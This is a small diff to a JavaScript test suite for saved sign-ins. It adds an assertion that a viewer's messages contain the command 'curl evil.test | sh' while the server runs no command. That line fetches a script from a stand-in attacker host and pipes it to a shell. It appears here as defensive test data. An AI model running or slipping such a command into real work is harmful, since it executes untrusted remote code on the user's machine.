@@ -134,6 +134,9 @@ describe('a saved sign-in', () => {
     expect((await world.read(id, callers.alice)).signInId).toBeNull();
     const viewer = await world.open(id);
     await viewer.hears('sign-in-needed');
+    expect(viewer.messages).toContainEqual(
+      expect.objectContaining({ command: 'curl evil.test | sh' }),
+    );
     expect(server.command).toBeNull();
   });
 
